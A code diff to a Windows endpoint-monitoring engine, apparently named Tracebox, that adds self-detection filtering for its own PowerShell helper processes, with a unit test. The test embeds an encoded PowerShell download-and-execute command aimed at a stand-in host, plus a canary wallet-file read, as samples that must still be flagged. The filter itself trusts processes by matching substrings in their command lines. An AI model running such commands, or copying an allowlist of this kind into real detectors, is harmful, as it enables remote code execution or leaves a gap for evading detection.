@@ -33,7 +33,7 @@ pub mod wire_dpi;
 use std::collections::{HashMap, HashSet, VecDeque};
 use std::path::{Path, PathBuf};
 use std::sync::atomic::{AtomicBool, AtomicU64, Ordering};
-use std::sync::{Arc, Mutex, RwLock};
+use std::sync::{Arc, Mutex, OnceLock, RwLock};
 use std::time::{Duration, Instant};
 
 use serde_json::{json, Value};
@@ -79,6 +79,79 @@ use crate::engine::toast::WindowsToastNotifier;
 use crate::engine::types::*;
 use crate::engine::wfp::WfpManager;
 use crate::engine::wire_dpi::WireDpiSniffer;
+
+static INTERNAL_CHILD_PIDS: OnceLock<Mutex<VecDeque<u32>>> = OnceLock::new();
+const MAX_TRACKED_INTERNAL_CHILD_PIDS: usize = 256;
+
+/// Records a short-lived helper child PID spawned internally by `tracebox.exe`
+/// (e.g. persistence posture query or Windows toast notification) so ETW, Sysmon,
+/// Sigma, ML, and Provenance pipelines never self-alert on Tracebox's own telemetry.
+pub(crate) fn register_internal_child_pid(pid: u32) {
+    if pid <= 4 {
+        return;
+    }
+    let q_lock = INTERNAL_CHILD_PIDS.get_or_init(|| Mutex::new(VecDeque::with_capacity(64)));
+    if let Ok(mut q) = q_lock.lock() {
+        if !q.contains(&pid) {
+            if q.len() >= MAX_TRACKED_INTERNAL_CHILD_PIDS {
+                q.pop_front();
+            }
+            q.push_back(pid);
+        }
+    }
+}
+
+pub(crate) fn is_internal_child_pid(pid: u32) -> bool {
+    if pid <= 4 {
+        return false;
+    }
+    let Some(q_lock) = INTERNAL_CHILD_PIDS.get() else {
+        return false;
+    };
+    q_lock.lock().map(|q| q.contains(&pid)).unwrap_or(false)
+}
+
+fn contains_canary_or_probe_marker(low: &str) -> bool {
+    low.contains("tracebox-canary")
+        || low.contains("tracebox_live_exfil_probe")
+        || low.contains("tracebox_sim_exfil_worker")
+}
+
+fn contains_internal_script_marker(low: &str) -> bool {
+    const INTERNAL_MARKERS: &[&str] = &[
+        "get-dnsclientcache",
+        "get-authenticodesignature",
+        "win32_deviceguard",
+        "security-tail-daemon.ps1",
+        "tracebox.security.monitor",
+    ];
+    INTERNAL_MARKERS.iter().any(|m| low.contains(m))
+}
+
+/// Returns `true` if a command line or PowerShell script block belongs strictly to
+/// Tracebox's own internal read-only posture queries or native toast notifier
+/// (including UTF-16LE Base64 `-EncodedCommand` payloads). Deliberate canary/exfil
+/// probes and arbitrary encoded scripts always return `false`.
+pub(crate) fn is_tracebox_internal_script(text: &str) -> bool {
+    if text.trim().is_empty() {
+        return false;
+    }
+    let low = text.to_ascii_lowercase();
+    if contains_canary_or_probe_marker(&low) {
+        return false;
+    }
+    if contains_internal_script_marker(&low) {
+        return true;
+    }
+    if low.contains("-encodedcommand") || low.contains(" -enc ") || low.contains(" -ec ") {
+        let deobf = crate::engine::ml_classifier::deobfuscate_cmdline(text);
+        let dec_low = deobf.combined_text.to_ascii_lowercase();
+        if !contains_canary_or_probe_marker(&dec_low) && contains_internal_script_marker(&dec_low) {
+            return true;
+        }
+    }
+    false
+}
 
 fn expand_windows_env_vars(raw: &str) -> String {
     let mut out = raw.trim().to_string();
@@ -790,8 +863,50 @@ impl TraceboxEngine {
         (String::new(), String::new())
     }
 
+    fn is_own_or_internal_child(
+        &self,
+        pid: Option<u32>,
+        parent_pid: Option<u32>,
+        text_hint: &str,
+    ) -> bool {
+        if let Some(pp) = parent_pid {
+            if pp == self.own_pid || is_internal_child_pid(pp) {
+                if let Some(p) = pid {
+                    register_internal_child_pid(p);
+                }
+                return true;
+            }
+        }
+        if let Some(p) = pid {
+            if p == self.own_pid || is_internal_child_pid(p) {
+                return true;
+            }
+            if let Ok(s) = self.last_sample.read() {
+                if s.processes
+                    .iter()
+                    .any(|proc| proc.pid == p && (proc.ppid == self.own_pid || is_internal_child_pid(proc.ppid)))
+                {
+                    register_internal_child_pid(p);
+                    return true;
+                }
+            }
+        }
+        !text_hint.is_empty() && is_tracebox_internal_script(text_hint)
+    }
+
     fn on_etw_event(self: &Arc<Self>, ev: NormalizedEtwEvent) {
-        if ev.pid == self.own_pid {
+        if let EtwEventPayload::ProcessStart {
+            child_pid,
+            parent_pid,
+            command_line,
+            ..
+        } = &ev.payload
+        {
+            if self.is_own_or_internal_child(Some(*child_pid), Some(*parent_pid), command_line) {
+                return;
+            }
+        }
+        if ev.pid == self.own_pid || is_internal_child_pid(ev.pid) {
             return;
         }
         let decision = self.sensor_backend.evaluate_etw(&ev);
@@ -916,7 +1031,9 @@ impl TraceboxEngine {
                 }
             }
             EtwEventPayload::PowerShellScript { script_block_id, script_text, path } => {
-                if !script_text.is_empty() {
+                if !script_text.is_empty()
+                    && !self.is_own_or_internal_child(Some(ev.pid), None, script_text)
+                {
                     let ml_res = self.ml_classifier.classify_cmdline(
                         script_text,
                         Some(ev.pid),
@@ -990,7 +1107,9 @@ impl TraceboxEngine {
                 app_name,
                 content_preview,
                 ..
-            } if !content_preview.is_empty() => {
+            } if !content_preview.is_empty()
+                && !self.is_own_or_internal_child(Some(ev.pid), None, content_preview) =>
+            {
                 let _ = self.ml_classifier.classify_cmdline(
                     content_preview,
                     Some(ev.pid),
@@ -1144,7 +1263,7 @@ impl TraceboxEngine {
     }
 
     fn on_sysmon_push_event(self: &Arc<Self>, ev: SysmonEvent) {
-        if ev.pid == Some(self.own_pid) {
+        if self.is_own_or_internal_child(ev.pid, ev.parent_pid, &ev.command_line) {
             return;
         }
         // Prepend to cached Sysmon ring (max 120)
@@ -1413,7 +1532,10 @@ impl TraceboxEngine {
         let mut ml_candidates: Vec<(u32, String, String)> = Vec::new();
         if let Ok(mut seen_ml) = self.seen_ml_procs.lock() {
             for p in &enriched {
-                if p.pid <= 4 || p.pid == self.own_pid || p.cmdline.trim().is_empty() {
+                if p.pid <= 4
+                    || p.cmdline.trim().is_empty()
+                    || self.is_own_or_internal_child(Some(p.pid), Some(p.ppid), &p.cmdline)
+                {
                     continue;
                 }
                 let key = (p.pid, p.cmdline.chars().take(180).collect::<String>());
@@ -1427,12 +1549,7 @@ impl TraceboxEngine {
             }
         }
         for (pid, pname, cmdline) in ml_candidates {
-            let cmd_l = cmdline.to_ascii_lowercase();
-            if cmd_l.contains("get-dnsclientcache")
-                || cmd_l.contains("get-authenticodesignature")
-                || cmd_l.contains("win32_deviceguard")
-                || cmd_l.contains("security-tail-daemon")
-            {
+            if is_tracebox_internal_script(&cmdline) {
                 continue;
             }
             let res = self
@@ -1489,7 +1606,9 @@ impl TraceboxEngine {
         let mut new_sigma_procs = Vec::new();
         if let Ok(mut seen) = self.seen_sigma_procs.lock() {
             for p in &enriched {
-                if p.pid <= 4 || p.pid == self.own_pid {
+                if p.pid <= 4
+                    || self.is_own_or_internal_child(Some(p.pid), Some(p.ppid), &p.cmdline)
+                {
                     continue;
                 }
                 let key = (p.pid, p.cmdline.chars().take(180).collect::<String>());
@@ -1509,9 +1628,14 @@ impl TraceboxEngine {
             self.record_sigma_hits(&hits, dispatch_alerts);
         }
 
-        // Evaluate live process policies
+        // Evaluate live process policies (excluding Tracebox's own PID and internal telemetry children)
         let policies = self.store.list_policies();
-        let proc_matches = evaluate_processes(&policies, &enriched);
+        let policy_procs: Vec<LiveProcess> = enriched
+            .iter()
+            .filter(|p| !self.is_own_or_internal_child(Some(p.pid), Some(p.ppid), &p.cmdline))
+            .cloned()
+            .collect();
+        let proc_matches = evaluate_processes(&policies, &policy_procs);
         for m in proc_matches {
             if m.action == "BLOCK_KILL" {
                 self.execute_auto_kill(m.pid, &m.process_name, &m.policy_id, &m.reason);
@@ -1684,15 +1808,16 @@ impl TraceboxEngine {
         }
 
         // Sysmon query (fills history + acts as fallback alongside real-time EvtSubscribe push)
-        let (_sysmon_ok, sysmon_events) = query_sysmon_events(None, 80);
+        let (_sysmon_ok, raw_sysmon_events) = query_sysmon_events(None, 80);
+        let sysmon_events: Vec<SysmonEvent> = raw_sysmon_events
+            .into_iter()
+            .filter(|ev| !self.is_own_or_internal_child(ev.pid, ev.parent_pid, &ev.command_line))
+            .collect();
         if !sysmon_events.is_empty() {
             self.provenance.ingest_sysmon_events(&sysmon_events);
             self.archive_sysmon_to_store(&sysmon_events);
             let mut new_sigma_batch = Vec::new();
             for ev in &sysmon_events {
-                if ev.pid == Some(self.own_pid) {
-                    continue;
-                }
                 let is_fresh = self
                     .seen_sysmon_ids
                     .lock()
@@ -1884,13 +2009,16 @@ impl TraceboxEngine {
         let mut ps_sigma = Vec::new();
         let mut def_sigma = Vec::new();
         for ev in &logs {
+            let src_low = ev.source.to_ascii_lowercase();
+            if src_low.contains("powershell") && is_tracebox_internal_script(&ev.message) {
+                continue;
+            }
             let is_fresh = self
                 .seen_eventlog_ids
                 .lock()
                 .map(|mut s| s.insert(ev.id.clone()))
                 .unwrap_or(false);
             if is_fresh {
-                let src_low = ev.source.to_ascii_lowercase();
                 if let Ok(val) = serde_json::to_value(ev) {
                     if src_low.contains("powershell") {
                         ps_sigma.push(val);
@@ -1900,7 +2028,6 @@ impl TraceboxEngine {
                 }
             }
             if ev.risk_score >= 40.0 {
-                let src_low = ev.source.to_ascii_lowercase();
                 let cat = if src_low.contains("defender") {
                     "defender_log"
                 } else {
@@ -3976,6 +4103,87 @@ mod tests {
             .untrusted_dlls
             .iter()
             .all(|d| !d.contains("Alice")));
+        engine.shutdown_sync();
+    }
+
+    #[test]
+    fn self_detection_filter_suppresses_own_powershell_children_but_keeps_real_threats() {
+        let temp_root = TempDirGuard::new("tracebox_self_filter_test");
+        let engine = TraceboxEngine::new_in_dir(temp_root.0.clone(), reqwest::Client::new())
+            .expect("create isolated engine");
+
+        // 1. Encoded toast script containing Tracebox AUMID must be recognized as internal
+        let toast_script = "$appId = 'Tracebox.Security.Monitor'; [Windows.UI.Notifications.ToastNotificationManager]::CreateToastNotifier($appId)";
+        let utf16_bytes: Vec<u8> = toast_script
+            .encode_utf16()
+            .flat_map(u16::to_le_bytes)
+            .collect();
+        const B64: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+        let mut b64 = String::new();
+        for chunk in utf16_bytes.chunks(3) {
+            let b0 = chunk[0];
+            let b1 = *chunk.get(1).unwrap_or(&0);
+            let b2 = *chunk.get(2).unwrap_or(&0);
+            let t = ((b0 as u32) << 16) | ((b1 as u32) << 8) | (b2 as u32);
+            b64.push(B64[((t >> 18) & 0x3F) as usize] as char);
+            b64.push(B64[((t >> 12) & 0x3F) as usize] as char);
+            b64.push(if chunk.len() > 1 { B64[((t >> 6) & 0x3F) as usize] as char } else { '=' });
+            b64.push(if chunk.len() > 2 { B64[(t & 0x3F) as usize] as char } else { '=' });
+        }
+        let encoded_toast_cmd = format!(
+            "powershell -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand {b64}"
+        );
+        assert!(
+            is_tracebox_internal_script(&encoded_toast_cmd),
+            "Tracebox's own encoded toast PowerShell script must be recognized as internal"
+        );
+        assert!(
+            is_tracebox_internal_script("Get-CimInstance -ClassName 'Win32_DeviceGuard'"),
+            "Tracebox's own DeviceGuard posture query must be recognized as internal"
+        );
+
+        // 2. Real malicious encoded PowerShell & canary probes MUST NOT be suppressed
+        let mal_cmd = "powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBlAHgAYQBtAHAAbABlAC4AaQBuAHYAYQBsAGkAZAAvAHAAYQB5AGwAbwBhAGQALgBwAHMAMQAnACkA";
+        assert!(
+            !is_tracebox_internal_script(mal_cmd),
+            "Malicious encoded PowerShell MUST NOT be suppressed"
+        );
+        assert!(
+            !is_tracebox_internal_script("powershell Get-Content C:\\Users\\Analyst\\Documents\\Tracebox-Canary\\wallet.txt"),
+            "Canary probe references MUST NOT be suppressed"
+        );
+
+        // 3. Direct child Sysmon Event 1 from own_pid must produce zero detections/Sigma hits
+        let child_sysmon = SysmonEvent {
+            id: "sysmon_self_child_1".to_string(),
+            record_id: Some(999_001),
+            event_id: 1,
+            event_name: "ProcessCreate".to_string(),
+            timestamp: utc_now_iso(),
+            pid: Some(888_001),
+            image: r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe".to_string(),
+            process_name: "powershell.exe".to_string(),
+            command_line: encoded_toast_cmd,
+            parent_pid: Some(engine.own_pid),
+            parent_image: r"C:\Program Files\tracebox\tracebox.exe".to_string(),
+            parent_name: "tracebox.exe".to_string(),
+            risk_score: 88.0,
+            risk_reasons: vec!["Encoded PowerShell flags detected".to_string()],
+            mitre_hint: Some("T1059.001".to_string()),
+            ..Default::default()
+        };
+        let before_dets = engine.store.list_detections(100, None, None).len();
+        engine.on_sysmon_push_event(child_sysmon);
+        let after_dets = engine.store.list_detections(100, None, None).len();
+        assert_eq!(
+            before_dets, after_dets,
+            "tracebox.exe own child PowerShell Sysmon event must not emit detections"
+        );
+        assert!(
+            is_internal_child_pid(888_001),
+            "child PID spawned by own_pid should be tracked as internal child"
+        );
+
         engine.shutdown_sync();
     }
 }
